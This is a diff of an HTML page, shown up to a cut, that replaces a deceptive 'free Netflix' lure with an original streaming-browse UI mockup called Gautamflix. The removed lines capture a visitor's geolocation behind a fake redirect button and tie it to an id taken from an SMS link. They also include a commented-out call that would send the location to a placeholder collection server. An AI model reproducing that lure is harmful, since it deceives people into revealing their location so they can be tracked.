@@ -1,100 +1,657 @@
-<!doctype html>
-<html lang="en">
-<head>
-<meta charset="utf-8" />
-<meta name="viewport" content="width=device-width,initial-scale=1" />
-<title>Share Current Location</title>
+<title>Gautamflix</title>
+<meta name="claude:search" content="Gautamflix, a dark streaming-browse page in the Netflix style with its own original brand and an invented catalog of films and shows. A visitor scrolls horizontal rows of posters, clicks one to open a detail panel with synopsis and cast, and can toggle Play and My List. Resembles a video-on-demand home screen or a UI design concept mockup.">
+<meta name="claude:viewport-fit-sides" content="cover">
 <style>
-  body { font-family: system-ui, -apple-system, Segoe UI, Roboto, Arial, sans-serif; padding: 20px; }
-  .card { max-width: 520px; margin: 0 auto; padding: 18px; border: 1px solid #e5e7eb; border-radius: 14px; }
-  button { padding: 10px 14px; border-radius: 10px; border: 0; cursor: pointer; }
-  .primary { background: #111827; color: #fff; }
-  .muted { color: #6b7280; font-size: 14px; }
-  .row { margin-top: 12px; }
-  code { background: #f3f4f6; padding: 2px 6px; border-radius: 6px; }
+  :root{
+    --bg:#0A0A0B;
+    --surface:#151518;
+    --surface-2:#1D1D21;
+    --text:#F5F3EF;
+    --muted:#A3A09C;
+    --accent:#E6363C;
+    --accent-ink:#2A0A0C;
+    --gold:#E3B23C;
+    --line: rgba(245,243,239,0.10);
+    --shadow: 0 18px 40px rgba(0,0,0,0.5);
+    color-scheme: dark;
+  }
+  *{ box-sizing:border-box; }
+  body{
+    background:var(--bg);
+    color:var(--text);
+    font-family:"Inter", ui-sans-serif, system-ui, sans-serif;
+    margin:0;
+    -webkit-font-smoothing:antialiased;
+  }
+  h1,h2,h3,.brand,.hero-title{
+    font-family:"Bebas Neue", "Oswald", Impact, sans-serif;
+    letter-spacing:0.01em;
+    font-weight:400;
+    text-wrap:balance;
+  }
+  a{ color:inherit; }
+  button{ font-family:inherit; }
+  .tabnum{ font-variant-numeric: tabular-nums; }
+
+  .wrap{
+    padding-left:max(20px, env(safe-area-inset-left,0px));
+    padding-right:max(20px, env(safe-area-inset-right,0px));
+    max-width:1400px;
+    margin:0 auto;
+  }
+
+  /* ---------- header ---------- */
+  header{
+    position:fixed;
+    top:env(safe-area-inset-top,0px);
+    left:0; right:0;
+    z-index:40;
+    background:linear-gradient(180deg, rgba(10,10,11,0.97), rgba(10,10,11,0.86));
+    border-bottom:1px solid var(--line);
+    backdrop-filter:blur(6px);
+  }
+  body::before{
+    content:"";
+    position:fixed; inset:0 0 auto;
+    height:env(safe-area-inset-top,0px);
+    z-index:41;
+    background:#0A0A0B;
+  }
+  header .bar{
+    display:flex;
+    align-items:center;
+    gap:28px;
+    padding-block:14px;
+  }
+  .brand{
+    font-size:1.5rem;
+    color:var(--accent);
+    letter-spacing:0.03em;
+    white-space:nowrap;
+    flex-shrink:0;
+  }
+  nav{ display:flex; gap:20px; overflow-x:auto; scrollbar-width:none; }
+  nav::-webkit-scrollbar{ display:none; }
+  nav a{
+    font-size:14px;
+    color:var(--text);
+    text-decoration:none;
+    white-space:nowrap;
+    opacity:0.85;
+    padding:6px 2px;
+  }
+  nav a:first-child{ opacity:1; font-weight:600; }
+  nav a:hover{ opacity:1; }
+  .spacer{ flex:1; }
+  .avatar{
+    width:30px; height:30px; border-radius:6px;
+    background:linear-gradient(135deg, var(--accent), var(--gold));
+    display:flex; align-items:center; justify-content:center;
+    font-size:13px; font-weight:700; color:#1a1010; flex-shrink:0;
+  }
+
+  /* ---------- hero ---------- */
+  .hero{
+    margin-top:calc(-1 * env(safe-area-inset-top,0px));
+    padding-top:calc(env(safe-area-inset-top,0px) + 3rem);
+    position:relative;
+    overflow:hidden;
+    background:
+      radial-gradient(60% 70% at 78% 18%, rgba(18,59,77,0.55), transparent 60%),
+      radial-gradient(70% 60% at 15% 60%, rgba(230,54,60,0.16), transparent 55%),
+      linear-gradient(170deg, #0B1820 0%, #0A0A0B 62%);
+  }
+  .hero::after{
+    content:"";
+    position:absolute; inset:0;
+    background-image:url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='120' height='120'%3E%3Cfilter id='n'%3E%3CfeTurbulence type='fractalNoise' baseFrequency='0.9' numOctaves='2' stitchTiles='stitch'/%3E%3CfeColorMatrix type='saturate' values='0'/%3E%3C/filter%3E%3Crect width='100%25' height='100%25' filter='url(%23n)' opacity='0.05'/%3E%3C/svg%3E");
+    mix-blend-mode:overlay;
+    pointer-events:none;
+  }
+  .hero-motif{
+    position:absolute; right:0; bottom:0; top:0;
+    width:min(60%, 560px);
+    opacity:.5;
+    pointer-events:none;
+  }
+  .hero-motif svg{ width:100%; height:100%; display:block; }
+  .hero-inner{ position:relative; padding-block:84px 56px; }
+  .eyebrow{
+    display:inline-flex; align-items:center; gap:8px;
+    font-size:12.5px; font-weight:700; letter-spacing:0.08em; text-transform:uppercase;
+    color:var(--gold); margin-bottom:14px;
+  }
+  .eyebrow::before{ content:"▦"; font-size:11px; }
+  .hero-title{
+    font-size:clamp(2.6rem, 8vw, 5rem);
+    line-height:0.95;
+    margin:0 0 16px;
+    max-width:14ch;
+  }
+  .hero-meta{
+    display:flex; flex-wrap:wrap; align-items:center; gap:10px;
+    font-size:14px; color:var(--muted); margin-bottom:18px;
+  }
+  .pill{
+    border:1px solid var(--line); border-radius:4px;
+    padding:2px 8px; font-size:12.5px; color:var(--text);
+  }
+  .hero-synopsis{
+    max-width:52ch; color:#D9D6D0; font-size:16px; line-height:1.55; margin:0 0 26px;
+  }
+  .hero-actions{ display:flex; flex-wrap:wrap; gap:12px; }
+  .btn{
+    display:inline-flex; align-items:center; gap:8px;
+    border:0; border-radius:6px; padding:12px 22px;
+    font-size:15px; font-weight:700; cursor:pointer;
+  }
+  .btn-play{ background:var(--text); color:#111; }
+  .btn-play:hover{ background:#fff; }
+  .btn-info{ background:rgba(255,255,255,0.14); color:var(--text); }
+  .btn-info:hover{ background:rgba(255,255,255,0.22); }
+
+  /* ---------- rows ---------- */
+  .rows{ padding-top:42px; padding-bottom:72px; }
+  .row{ margin-bottom:38px; }
+  .row-head{
+    display:flex; align-items:baseline; justify-content:space-between;
+    margin-bottom:12px;
+  }
+  .row-title{ font-size:1.4rem; letter-spacing:0.015em; margin:0; }
+  .row-nav{ display:flex; gap:8px; }
+  .row-nav button{
+    width:30px; height:30px; border-radius:50%;
+    background:var(--surface-2); border:1px solid var(--line); color:var(--text);
+    cursor:pointer; font-size:14px; line-height:1;
+  }
+  .row-nav button:hover{ background:#262629; }
+  .rail{
+    display:flex; gap:12px;
+    overflow-x:auto; scroll-snap-type:x mandatory;
+    padding-bottom:6px; margin:0 -2px;
+    scrollbar-width:none;
+  }
+  .rail::-webkit-scrollbar{ display:none; }
+  .card{
+    scroll-snap-align:start;
+    min-width:0;
+    flex:0 0 auto;
+    width:230px;
+    border:0; padding:0; text-align:left; cursor:pointer;
+    background:none; color:inherit;
+    border-radius:6px; overflow:hidden;
+    transition:transform .18s ease;
+  }
+  .card:hover, .card:focus-visible{ transform:scale(1.05); z-index:2; outline:none; }
+  .card:focus-visible .poster{ box-shadow:0 0 0 2px var(--accent); }
+  .poster{
+    position:relative;
+    aspect-ratio:2/3;
+    border-radius:6px;
+    display:flex; flex-direction:column; justify-content:flex-end;
+    padding:12px;
+    box-shadow:var(--shadow);
+    overflow:hidden;
+  }
+  .motif{ position:absolute; inset:0; opacity:.9; }
+  .motif svg{ width:100%; height:100%; display:block; }
+  .fade{
+    position:absolute; inset:auto 0 0 0; height:62%;
+    background:linear-gradient(to top, rgba(0,0,0,.75), rgba(0,0,0,0) 100%);
+  }
+  .play-chip{
+    position:absolute; top:8px; right:8px;
+    width:30px; height:30px; border-radius:50%;
+    background:rgba(10,10,11,0.55); border:1px solid rgba(255,255,255,0.35);
+    color:#fff; font-size:12px; cursor:pointer;
+    display:flex; align-items:center; justify-content:center;
+    backdrop-filter:blur(2px);
+  }
+  .play-chip:hover{ background:rgba(10,10,11,0.82); }
+  .poster .badge{
+    position:absolute; top:8px; left:8px;
+    font-size:10.5px; font-weight:800; letter-spacing:0.04em;
+    padding:3px 7px; border-radius:3px; background:var(--accent); color:#fff;
+  }
+  .poster .badge.gold{ background:var(--gold); color:#2a1d04; }
+  .poster .ptitle{
+    font-family:"Bebas Neue", sans-serif;
+    font-size:1.3rem; line-height:1.02;
+    text-shadow:0 2px 10px rgba(0,0,0,0.7);
+  }
+  .poster .ptags{
+    font-size:11px; color:rgba(255,255,255,0.78); margin-top:4px;
+  }
+  .progress{
+    height:3px; background:rgba(255,255,255,0.25); border-radius:2px; margin-top:8px; overflow:hidden;
+  }
+  .progress > span{ display:block; height:100%; background:var(--accent); }
+
+  /* ---------- modal ---------- */
+  .scrim{
+    position:fixed; inset:0; background:rgba(5,5,6,0.78);
+    display:flex; align-items:center; justify-content:center;
+    padding:20px; z-index:60;
+  }
+  .modal{
+    width:100%; max-width:640px; max-height:86vh; overflow-y:auto;
+    background:var(--surface); border-radius:10px; box-shadow:var(--shadow);
+  }
+  .modal-art{
+    aspect-ratio:16/8; position:relative;
+    display:flex; align-items:flex-end; padding:22px;
+    overflow:hidden;
+  }
+  .modal-art .motif{ opacity:.75; }
+  .modal-art .fade{ height:75%; }
+  .modal-close{
+    position:absolute; top:14px; right:14px;
+    width:34px; height:34px; border-radius:50%;
+    background:rgba(10,10,11,0.65); border:1px solid var(--line); color:#fff;
+    font-size:16px; cursor:pointer;
+  }
+  .modal-art .mtitle{ font-size:2rem; text-shadow:0 2px 10px rgba(0,0,0,0.7); }
+  .modal-body{ padding:22px 26px 28px; }
+  .modal-actions{ display:flex; gap:10px; margin-bottom:18px; }
+  .icon-btn{
+    width:40px; height:40px; border-radius:50%;
+    border:1.5px solid var(--line); background:transparent; color:var(--text);
+    font-size:16px; cursor:pointer; display:flex; align-items:center; justify-content:center;
+  }
+  .icon-btn.on{ border-color:var(--text); background:rgba(255,255,255,0.08); }
+  .modal-meta{ font-size:13.5px; color:var(--muted); margin-bottom:14px; display:flex; flex-wrap:wrap; gap:8px; align-items:center; }
+  .modal-synopsis{ font-size:15px; line-height:1.6; color:#E7E4DE; margin:0 0 14px; max-width:60ch; }
+  .modal-cast{ font-size:13.5px; color:var(--muted); }
+  .modal-cast b{ color:var(--text); font-weight:600; }
+
+  /* ---------- toast ---------- */
+  .toast{
+    position:fixed; left:50%; bottom:max(24px, env(safe-area-inset-bottom,0px));
+    transform:translate(-50%, 140%);
+    background:var(--surface-2); border:1px solid var(--line);
+    color:var(--text); padding:12px 18px; border-radius:8px;
+    font-size:14px; box-shadow:var(--shadow);
+    transition:transform .25s ease; z-index:80;
+  }
+  .toast.show{ transform:translate(-50%, 0); }
+
+  footer{
+    border-top:1px solid var(--line);
+    padding-block:28px;
+    padding-bottom:max(28px, env(safe-area-inset-bottom,0px));
+  }
+  footer p{ color:var(--muted); font-size:12.5px; max-width:60ch; line-height:1.6; margin:0; }
+
+  @media (max-width:640px){
+    .hero-inner{ padding-block:64px 40px; }
+    .card{ width:148px; }
+    nav{ gap:14px; }
+    header .bar{ gap:16px; }
+  }
 </style>
-</head>
-<body>
-  <div class="card">
-    <h2>Click to enjoy Free Netflix service</h2>
-    <p class="muted">Unlimited free access to netflix service, moview and shows all at one place.</p>
 
-    <div class="row">
-      <button id="share" class="primary">Redirect to Netflix</button>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Bebas+Neue&family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+
+<header>
+  <div class="wrap bar">
+    <div class="brand">GAUTAMFLIX</div>
+    <nav>
+      <a href="#">Home</a>
+      <a href="#">Shows</a>
+      <a href="#">Movies</a>
+      <a href="#">New &amp; Trending</a>
+      <a href="#">My List</a>
+    </nav>
+    <div class="spacer"></div>
+    <div class="avatar">G</div>
+  </div>
+</header>
+
+<section class="hero">
+  <div class="hero-motif" aria-hidden="true"><svg viewBox="0 0 300 450" preserveAspectRatio="xMidYMid slice"><circle cx="210" cy="330" r="70" fill="none" stroke="rgba(255,255,255,.35)" stroke-width="6"/><circle cx="210" cy="330" r="30" fill="rgba(255,255,255,.18)"/><line x1="210" y1="260" x2="210" y2="400" stroke="rgba(255,255,255,.25)" stroke-width="3"/><line x1="140" y1="330" x2="280" y2="330" stroke="rgba(255,255,255,.25)" stroke-width="3"/><line x1="30" y1="40" x2="10" y2="110" stroke="rgba(255,255,255,.3)" stroke-width="3"/><line x1="70" y1="60" x2="50" y2="130" stroke="rgba(255,255,255,.3)" stroke-width="3"/><line x1="110" y1="30" x2="90" y2="100" stroke="rgba(255,255,255,.25)" stroke-width="3"/><line x1="150" y1="10" x2="130" y2="80" stroke="rgba(255,255,255,.2)" stroke-width="3"/></svg></div>
+  <div class="wrap hero-inner">
+    <div class="eyebrow">Gautamflix Original</div>
+    <h1 class="hero-title">MONSOON HEIST</h1>
+    <div class="hero-meta">
+      <span class="pill">16+</span>
+      <span>2026</span>
+      <span>·</span>
+      <span>1 Season</span>
+      <span>·</span>
+      <span>4K Ultra HD</span>
     </div>
+    <p class="hero-synopsis">A rain-soaked city, a vault that opens once a year, and a crew with nothing left to lose — the last job before the monsoon washes away every trace of them.</p>
+    <div class="hero-actions">
+      <button class="btn btn-play" data-play="monsoon-heist">▶ Play</button>
+      <button class="btn btn-info" data-open="monsoon-heist">ⓘ More Info</button>
+    </div>
+  </div>
+</section>
 
-    <div id="status" class="row muted"></div>
-    <div id="coords" class="row"></div>
-    <div id="links" class="row"></div>
+<main class="wrap rows">
+
+  <div class="row" data-row>
+    <div class="row-head">
+      <h2 class="row-title">Trending Now</h2>
+      <div class="row-nav"><button data-dir="-1">‹</button><button data-dir="1">›</button></div>
+    </div>
+    <div class="rail" data-rail
+      data-items="ember-protocol,last-over,glass-orchard,nightjar,paper-kingdoms,salt-static,low-tide"></div>
   </div>
 
+  <div class="row" data-row>
+    <div class="row-head">
+      <h2 class="row-title">Continue Watching</h2>
+      <div class="row-nav"><button data-dir="-1">‹</button><button data-dir="1">›</button></div>
+    </div>
+    <div class="rail" data-rail
+      data-items="nightjar,paper-kingdoms,last-over,glass-orchard,low-tide"
+      data-progress="62,18,80,40,25"></div>
+  </div>
+
+  <div class="row" data-row>
+    <div class="row-head">
+      <h2 class="row-title">Gautamflix Originals</h2>
+      <div class="row-nav"><button data-dir="-1">‹</button><button data-dir="1">›</button></div>
+    </div>
+    <div class="rail" data-rail
+      data-items="monsoon-heist,ash-marigold,signal-lost,quiet-firm,copper-season,dustlight"></div>
+  </div>
+
+  <div class="row" data-row>
+    <div class="row-head">
+      <h2 class="row-title">Because you watched Monsoon Heist</h2>
+      <div class="row-nav"><button data-dir="-1">‹</button><button data-dir="1">›</button></div>
+    </div>
+    <div class="rail" data-rail
+      data-items="ember-protocol,nightjar,vault-7b,red-ledger,signal-lost,blacktop-run"></div>
+  </div>
+
+</main>
+
+<footer>
+  <div class="wrap">
+    <p>Gautamflix is an original UI design concept — its own name, brand and catalog of invented titles. It isn't affiliated with or a copy of any real streaming service.</p>
+  </div>
+</footer>
+
+<div class="toast" id="toast"></div>
+
 <script>
-(function () {
-  const q = new URLSearchParams(location.search);
-  const userId = q.get("u") || ""; // optional identifier you include in the SMS link
+(function(){
+  "use strict";
 
-  const statusEl = document.getElementById("status");
-  const coordsEl = document.getElementById("coords");
-  const linksEl = document.getElementById("links");
-  const btn = document.getElementById("share");
+  var PALETTE = {
+    heist:   ["#0B3142","#123B4D"],
+    action:  ["#241418","#4A1620"],
+    drama:   ["#2A1620","#4A2030"],
+    comedy:  ["#3A2A12","#5C3D16"],
+    doc:     ["#2A2A18","#46451F"],
+    mystery: ["#1C1630","#2E2350"],
+    sports:  ["#0F2E1E","#1D4A30"],
+    period:  ["#2E2014","#4A3420"],
+    survival:["#15242B","#223A44"],
+    legal:   ["#1A2230","#2C3A4C"],
+    family:  ["#3A1F16","#5A3224"],
+    western: ["#3A2418","#5C3A22"],
+    crime:   ["#2A0E12","#45151C"]
+  };
 
-  function setStatus(msg) { statusEl.textContent = msg; }
+  var TITLES = {
+    "monsoon-heist": { t:"Monsoon Heist", genre:"heist", tags:["Heist","Thriller"], year:2026, rating:"16+", kind:"1 Season", badge:"ORIGINAL",
+      synopsis:"A rain-soaked city, a vault that opens once a year, and a crew with nothing left to lose — the last job before the monsoon washes away every trace of them.",
+      cast:"Reva Khanna, Imran Sett, Diya Oberoi" },
+    "ember-protocol": { t:"Ember Protocol", genre:"action", tags:["Sci-Fi","Action"], year:2025, rating:"16+", kind:"2h 8m",
+      synopsis:"A decommissioned defense AI starts making its own calls, and the engineer who built it is the only one who can talk it down before the next one is final.",
+      cast:"Aakash Rai, Noor Firdaus" },
+    "last-over": { t:"The Last Over", genre:"sports", tags:["Sports","Drama"], year:2026, rating:"U/A", kind:"6 Episodes", badge:"TOP 10",
+      synopsis:"A fading fast bowler gets one more season to prove the selectors wrong, on a knee that isn't built for it anymore.",
+      cast:"Vikram Solanki, Harleen Kaur" },
+    "glass-orchard": { t:"Glass Orchard", genre:"drama", tags:["Drama"], year:2024, rating:"U/A", kind:"1h 52m",
+      synopsis:"Three estranged sisters return to the family orchard to settle an inheritance, and end up settling a lot more than that.",
+      cast:"Meher Anand, Tara Vohra, Ishita Banerjee" },
+    "nightjar": { t:"Nightjar", genre:"mystery", tags:["Thriller","Mystery"], year:2026, rating:"A", kind:"1h 47m",
+      synopsis:"A night-shift radio host starts receiving calls from a number that was disconnected a decade ago.",
+      cast:"Devansh Oak, Priyal Mathur" },
+    "paper-kingdoms": { t:"Paper Kingdoms", genre:"comedy", tags:["Comedy"], year:2025, rating:"U", kind:"1h 38m",
+      synopsis:"Two rival stationery-shop owners accidentally merge businesses, and their families, in the same disastrous week.",
+      cast:"Rohan Pillai, Sana Qureshi" },
+    "salt-static": { t:"Salt & Static", genre:"doc", tags:["Documentary"], year:2023, rating:"U", kind:"1h 20m",
+      synopsis:"Inside the last analog radio station on the coast, and the three people determined to keep it on air.",
+      cast:"Featuring the crew of Coastal 94.3" },
+    "low-tide": { t:"Low Tide", genre:"mystery", tags:["Mystery"], year:2025, rating:"U/A", kind:"3 Seasons",
+      synopsis:"Every year the tide pulls something new out of the harbor. This year, it's a name everyone in town recognizes.",
+      cast:"Farah Dastur, Kabir Sachdev" },
+    "ash-marigold": { t:"Ash & Marigold", genre:"period", tags:["Period","Drama"], year:2025, rating:"U/A", kind:"8 Episodes", badge:"ORIGINAL",
+      synopsis:"A dye-house apprentice in 1920s Surat uncovers a ledger that could ruin the family who trained her.",
+      cast:"Alisha Puri, Nikhil Dastidar" },
+    "signal-lost": { t:"Signal Lost", genre:"survival", tags:["Survival","Thriller"], year:2026, rating:"16+", kind:"1h 56m", badge:"ORIGINAL",
+      synopsis:"A research team loses contact with the mainland forty minutes before the storm wall hits the station.",
+      cast:"Omkar Bhide, Lesley Fernandes" },
+    "quiet-firm": { t:"The Quiet Firm", genre:"legal", tags:["Legal","Drama"], year:2024, rating:"U/A", kind:"2 Seasons", badge:"ORIGINAL",
+      synopsis:"The smallest law office in the city keeps winning cases no one else will take. Someone wants to know why.",
+      cast:"Shalini Rau, Ferdinand D'Souza" },
+    "copper-season": { t:"Copper Season", genre:"family", tags:["Family","Drama"], year:2023, rating:"U", kind:"1 Season", badge:"ORIGINAL",
+      synopsis:"A family's copperware workshop survives three generations, a flood, and one very inconvenient inheritance dispute.",
+      cast:"Geetanjali Rawal, Yusuf Merchant" },
+    "dustlight": { t:"Dustlight", genre:"western", tags:["Western"], year:2026, rating:"16+", kind:"1h 58m", badge:"ORIGINAL",
+      synopsis:"A retired railway surveyor is pulled back to the frontier town he mapped, now claimed by the company he once worked for.",
+      cast:"Rustom Ghadiali, Noyonika Sen" },
+    "vault-7b": { t:"Vault 7B", genre:"heist", tags:["Heist"], year:2024, rating:"16+", kind:"1h 51m",
+      synopsis:"The safest vault in the country has one flaw: the architect who built it is broke and has nothing left to lose.",
+      cast:"Imran Sett, Chaitra Kamath" },
+    "red-ledger": { t:"Red Ledger", genre:"crime", tags:["Crime","Drama"], year:2025, rating:"A", kind:"5 Episodes",
+      synopsis:"An auditor finds one wrong number in a shipping company's books, and it unravels fifteen years of the wrong kind of business.",
+      cast:"Nawab Trivedi, Esha Kalra" },
+    "blacktop-run": { t:"Blacktop Run", genre:"action", tags:["Action"], year:2026, rating:"16+", kind:"1h 44m",
+      synopsis:"A disgraced rally driver gets one shot at redemption: outrun a convoy that isn't supposed to exist.",
+      cast:"Zorawar Bakshi, Mallika Sen" }
+  };
 
-  async function sendToServer(lat, lng, acc) {
-    // OPTIONAL: replace with your endpoint to record the location
-    // await fetch("https://api.yourdomain.com/collect-location", {
-    //   method: "POST",
-    //   headers: { "Content-Type": "application/json" },
-    //   body: JSON.stringify({ userId, lat, lng, accuracy: acc, ts: Date.now() })
-    // });
+  var MOTIF = {
+    heist: '<svg viewBox="0 0 300 450" preserveAspectRatio="xMidYMid slice"><circle cx="210" cy="330" r="70" fill="none" stroke="rgba(255,255,255,.35)" stroke-width="6"/><circle cx="210" cy="330" r="30" fill="rgba(255,255,255,.18)"/><line x1="210" y1="260" x2="210" y2="400" stroke="rgba(255,255,255,.25)" stroke-width="3"/><line x1="140" y1="330" x2="280" y2="330" stroke="rgba(255,255,255,.25)" stroke-width="3"/><line x1="30" y1="40" x2="10" y2="110" stroke="rgba(255,255,255,.3)" stroke-width="3"/><line x1="70" y1="60" x2="50" y2="130" stroke="rgba(255,255,255,.3)" stroke-width="3"/></svg>',
+    action: '<svg viewBox="0 0 300 450" preserveAspectRatio="xMidYMid slice"><polygon points="150,40 120,180 170,180 130,320 220,150 170,150 200,40" fill="rgba(255,255,255,.22)"/><line x1="20" y1="380" x2="140" y2="380" stroke="rgba(255,255,255,.3)" stroke-width="4"/><line x1="40" y1="400" x2="180" y2="400" stroke="rgba(255,255,255,.2)" stroke-width="4"/></svg>',
+    drama: '<svg viewBox="0 0 300 450" preserveAspectRatio="xMidYMid slice"><polygon points="20,400 20,330 60,300 100,330 100,400" fill="rgba(255,255,255,.18)"/><circle cx="230" cy="340" r="45" fill="rgba(255,255,255,.15)"/><rect x="210" y="380" width="40" height="20" fill="rgba(255,255,255,.15)"/><line x1="0" y1="400" x2="300" y2="400" stroke="rgba(255,255,255,.25)" stroke-width="3"/></svg>',
+    comedy: '<svg viewBox="0 0 300 450" preserveAspectRatio="xMidYMid slice"><polyline points="20,80 50,50 80,80 110,50 140,80 170,50 200,80" fill="none" stroke="rgba(255,255,255,.3)" stroke-width="5"/><circle cx="60" cy="150" r="6" fill="rgba(255,255,255,.3)"/><circle cx="120" cy="190" r="4" fill="rgba(255,255,255,.3)"/><circle cx="200" cy="140" r="5" fill="rgba(255,255,255,.3)"/><circle cx="240" cy="210" r="7" fill="rgba(255,255,255,.25)"/></svg>',
+    doc: '<svg viewBox="0 0 300 450" preserveAspectRatio="xMidYMid slice"><polygon points="150,380 130,160 170,160" fill="none" stroke="rgba(255,255,255,.3)" stroke-width="4"/><path d="M110 120 A70 70 0 0 1 190 120" fill="none" stroke="rgba(255,255,255,.25)" stroke-width="4"/><path d="M90 90 A110 110 0 0 1 210 90" fill="none" stroke="rgba(255,255,255,.18)" stroke-width="4"/></svg>',
+    mystery: '<svg viewBox="0 0 300 450" preserveAspectRatio="xMidYMid slice"><path d="M220 90 A50 50 0 1 0 220 190 A38 38 0 1 1 220 90 Z" fill="rgba(255,255,255,.22)"/><path d="M0 360 Q40 340 80 360 T160 360 T240 360 T320 360" fill="none" stroke="rgba(255,255,255,.2)" stroke-width="4"/><path d="M0 390 Q40 370 80 390 T160 390 T240 390 T320 390" fill="none" stroke="rgba(255,255,255,.15)" stroke-width="4"/></svg>',
+    sports: '<svg viewBox="0 0 300 450" preserveAspectRatio="xMidYMid slice"><line x1="90" y1="370" x2="190" y2="260" stroke="rgba(255,255,255,.3)" stroke-width="14" stroke-linecap="round"/><circle cx="210" cy="230" r="12" fill="rgba(255,255,255,.3)"/><path d="M40 300 Q120 260 200 300" fill="none" stroke="rgba(255,255,255,.18)" stroke-width="3"/></svg>',
+    period: '<svg viewBox="0 0 300 450" preserveAspectRatio="xMidYMid slice"><path d="M60 60 C100 60 120 100 90 130 C60 160 70 200 110 200 C150 200 160 150 140 120" fill="none" stroke="rgba(255,255,255,.28)" stroke-width="4"/><circle cx="60" cy="60" r="5" fill="rgba(255,255,255,.3)"/></svg>',
+    survival: '<svg viewBox="0 0 300 450" preserveAspectRatio="xMidYMid slice"><polygon points="0,330 60,250 110,300 170,210 230,290 300,250 300,400 0,400" fill="rgba(255,255,255,.16)"/><path d="M0 360 Q30 345 60 360 T120 360 T180 360 T240 360 T300 360" fill="none" stroke="rgba(255,255,255,.25)" stroke-width="4"/></svg>',
+    legal: '<svg viewBox="0 0 300 450" preserveAspectRatio="xMidYMid slice"><rect x="70" y="200" width="18" height="170" fill="rgba(255,255,255,.2)"/><rect x="130" y="200" width="18" height="170" fill="rgba(255,255,255,.2)"/><rect x="190" y="200" width="18" height="170" fill="rgba(255,255,255,.2)"/><rect x="50" y="180" width="180" height="16" fill="rgba(255,255,255,.22)"/><rect x="50" y="370" width="180" height="14" fill="rgba(255,255,255,.22)"/></svg>',
+    family: '<svg viewBox="0 0 300 450" preserveAspectRatio="xMidYMid slice"><path d="M110 340 Q110 300 150 300 Q190 300 190 340 L180 380 Q150 390 120 380 Z" fill="rgba(255,255,255,.2)"/><ellipse cx="150" cy="300" rx="40" ry="10" fill="rgba(255,255,255,.3)"/><path d="M130 240 Q130 215 150 215 Q170 215 170 240 L163 262 Q150 268 137 262 Z" fill="rgba(255,255,255,.14)"/></svg>',
+    western: '<svg viewBox="0 0 300 450" preserveAspectRatio="xMidYMid slice"><circle cx="220" cy="190" r="55" fill="rgba(255,255,255,.18)"/><line x1="0" y1="310" x2="300" y2="310" stroke="rgba(255,255,255,.3)" stroke-width="4"/><rect x="50" y="250" width="14" height="70" rx="7" fill="rgba(255,255,255,.22)"/><rect x="36" y="270" width="14" height="30" rx="7" fill="rgba(255,255,255,.22)"/><rect x="64" y="265" width="14" height="35" rx="7" fill="rgba(255,255,255,.22)"/></svg>',
+    crime: '<svg viewBox="0 0 300 450" preserveAspectRatio="xMidYMid slice"><circle cx="180" cy="180" r="45" fill="none" stroke="rgba(255,255,255,.3)" stroke-width="6"/><line x1="212" y1="212" x2="250" y2="250" stroke="rgba(255,255,255,.3)" stroke-width="8" stroke-linecap="round"/><line x1="40" y1="330" x2="220" y2="330" stroke="rgba(255,255,255,.2)" stroke-width="3"/><line x1="40" y1="350" x2="200" y2="350" stroke="rgba(255,255,255,.15)" stroke-width="3"/><line x1="40" y1="370" x2="230" y2="370" stroke="rgba(255,255,255,.15)" stroke-width="3"/></svg>'
+  };
+
+  function grad(genre){
+    var c = PALETTE[genre] || PALETTE.drama;
+    return "linear-gradient(195deg, " + c[1] + " 0%, " + c[0] + " 100%)";
+  }
+  function motif(genre){ return MOTIF[genre] || MOTIF.drama; }
+
+  function buildCard(id, progress){
+    var d = TITLES[id];
+    if(!d) return null;
+    var btn = document.createElement("div");
+    btn.className = "card";
+    btn.setAttribute("data-open", id);
+    btn.setAttribute("role", "button");
+    btn.tabIndex = 0;
+    btn.setAttribute("aria-label", "Open details for " + d.t);
+    var badge = d.badge ? '<span class="badge' + (d.badge==="TOP 10"?" gold":"") + '">' + d.badge + '</span>' : "";
+    var prog = (progress !== undefined) ? '<div class="progress"><span style="width:' + progress + '%"></span></div>' : "";
+    btn.innerHTML =
+      '<div class="poster" style="background:' + grad(d.genre) + '">' +
+        '<div class="motif" aria-hidden="true">' + motif(d.genre) + '</div>' +
+        '<div class="fade"></div>' +
+        badge +
+        '<button class="play-chip" data-play-card aria-label="Play ' + d.t + '">▶</button>' +
+        '<div class="ptitle">' + d.t + '</div>' +
+        '<div class="ptags">' + d.tags.join(" · ") + ' · ' + d.kind + '</div>' +
+        prog +
+      '</div>';
+    return btn;
   }
 
-  function openMaps(lat, lng) {
-    // Works on iOS/Android/desktop
-    const gmaps = `https://www.google.com/maps/search/?api=1&query=${lat},${lng}`;
-    window.location.href = gmaps;
-  }
+  document.querySelectorAll("[data-rail]").forEach(function(rail){
+    var ids = rail.getAttribute("data-items").split(",");
+    var progs = rail.getAttribute("data-progress");
+    progs = progs ? progs.split(",") : null;
+    ids.forEach(function(id, i){
+      var card = buildCard(id, progs ? progs[i] : undefined);
+      if(card) rail.appendChild(card);
+    });
+  });
 
-  function onSuccess(pos) {
-    const { latitude: lat, longitude: lng, accuracy: acc } = pos.coords;
-    setStatus("Location captured ✅");
-    coordsEl.innerHTML = `<strong>Lat:</strong> ${lat.toFixed(6)} &nbsp; <strong>Lng:</strong> ${lng.toFixed(6)} &nbsp; <strong>±</strong> ${Math.round(acc)} m`;
-    linksEl.innerHTML = `
-      <div class="row">
-        <a href="https://www.google.com/maps/search/?api=1&query=${lat},${lng}">Open in Google Maps</a>
-      </div>
-      <div class="row">
-        <small class="muted">Shareable link: <code>https://www.google.com/maps?q=${lat},${lng}</code></small>
-      </div>
-    `;
-    // fire-and-forget server log (optional)
-    sendToServer(lat, lng, acc).catch(()=>{});
-    // auto-redirect to Maps after 2s (optional). Comment out if you prefer staying on the page.
-    setTimeout(() => openMaps(lat, lng), 2000);
-  }
+  document.querySelectorAll("[data-row]").forEach(function(row){
+    var rail = row.querySelector("[data-rail]");
+    row.querySelectorAll("[data-dir]").forEach(function(btn){
+      btn.addEventListener("click", function(){
+        var dir = parseInt(btn.getAttribute("data-dir"), 10);
+        rail.scrollBy({ left: dir * (rail.clientWidth * 0.8), behavior: "smooth" });
+      });
+    });
+  });
 
-  function onError(err) {
